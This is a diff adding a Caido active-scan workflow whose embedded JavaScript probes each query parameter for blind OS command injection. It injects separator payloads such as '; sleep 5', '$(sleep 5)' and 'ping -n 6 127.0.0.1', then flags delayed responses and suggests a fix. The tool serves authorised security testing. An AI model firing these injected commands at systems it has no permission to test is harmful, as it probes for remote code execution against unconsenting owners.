@@ -1,0 +1,91 @@
+{
+  "description": "Injects shell command-separators followed by a time delay into each query parameter and measures the response time. Command injection is often blind (no output), so a reliable ~5s delay is the proof. Covers *nix and Windows separators and inline-execution forms.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 OS Command Injection Prober (time-based)\n * ============================================================================\n *  WHAT IT DOES\n *    Injects shell command-separators followed by a time delay into each query\n *    parameter and measures the response time. Command injection is often blind\n *    (no output), so a reliable ~5s delay is the proof. Covers *nix and Windows\n *    separators and inline-execution forms.\n *\n *  HOW TO RUN\n *    Right-click request -> Run workflow -> Command Injection Prober.\n *    Build: Active Start -> Javascript(this) -> Active End.\n *\n *  \u26a0 Runs commands on the target host if vulnerable. Authorised targets only.\n *\n *  @param {HttpInput} input\n *  @param {SDK} sdk\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"CmdInj Prober: no request.\"); return; }\n\n  const sendWithParam = async (paramName, payload, baseValue) => {\n    const spec = request.toSpec();\n    const query = request.getQuery() || \"\";\n    const parts = query.split(\"&\").filter(Boolean);\n    let replaced = false;\n    const rebuilt = parts.map((p) => {\n      const eq = p.indexOf(\"=\");\n      const name = eq === -1 ? p : p.slice(0, eq);\n      const val = eq === -1 ? \"\" : p.slice(eq + 1);\n      if (name === paramName) { replaced = true; return name + \"=\" + encodeURIComponent((baseValue ?? val) + payload); }\n      return p;\n    });\n    if (!replaced) rebuilt.push(paramName + \"=\" + encodeURIComponent(payload));\n    const newQuery = rebuilt.join(\"&\");\n    try { spec.setQuery(newQuery); }\n    catch (e) { try { spec.setPath(request.getPath() + \"?\" + newQuery); } catch (e2) {} }\n    const t0 = Date.now();\n    const res = await sdk.requests.send(spec);\n    return { res, ms: Date.now() - t0 };\n  };\n\n  // Separators x delay commands. 5s sleep / ping on both *nix & Windows.\n  const payloads = [\n    `; sleep 5`,\n    `| sleep 5`,\n    `|| sleep 5`,\n    `& sleep 5`,\n    `&& sleep 5`,\n    `$(sleep 5)`,\n    \"`sleep 5`\",\n    `%0asleep 5`,\n    `; ping -c 5 127.0.0.1`,\n    `& ping -n 6 127.0.0.1`,   // Windows\n    `| ping -n 6 127.0.0.1`,\n  ];\n\n  const query = request.getQuery() || \"\";\n  const params = query.split(\"&\").filter(Boolean).map((p) => {\n    const eq = p.indexOf(\"=\");\n    return { name: eq === -1 ? p : p.slice(0, eq), value: eq === -1 ? \"\" : decodeURIComponent(p.slice(eq + 1)) };\n  });\n  if (!params.length) { sdk.console.log(\"CmdInj Prober: no query params.\"); return; }\n\n  for (const { name, value } of params) {\n    // Baseline timing first, so we compare against the app's normal speed.\n    let baseline = 0;\n    try { baseline = (await sendWithParam(name, \"\", value)).ms; } catch (e) {}\n\n    for (const p of payloads) {\n      try {\n        const { ms, res } = await sendWithParam(name, p, value);\n        if (ms >= 4500 && ms - baseline >= 3500) {\n          sdk.console.log(`[CmdInj] param \"${name}\" delayed ${ms}ms (baseline ${baseline}ms) on ${p}`);\n          await sdk.findings.create({\n            title: `OS command injection (time-based) \u2014 param \"${name}\"`,\n            description:\n              `Param \"${name}\" on ${request.getPath()} (${request.getHost()}) delayed the response by ` +\n              `${ms}ms (baseline ${baseline}ms) when injected with ${JSON.stringify(p)}. ` +\n              `This indicates the input reaches a shell. Confirm with a second run and an OOB payload ` +\n              `(nslookup to your interactsh host). Fix: never pass user input to a shell; use exec APIs ` +\n              `with argument arrays and strict allow-lists.`,\n            reporter: \"Active: Command Injection Prober\",\n            request: res.request,\n          });\n          return; // one solid proof is enough\n        }\n      } catch (e) {}\n    }\n  }\n  sdk.console.log(\"CmdInj Prober: no timing-based command injection detected.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "617b9da3-7b80-4b36-9795-4548dfa00e85",
+  "kind": "active",
+  "name": "OS Command Injection Prober (time-based)"
+}
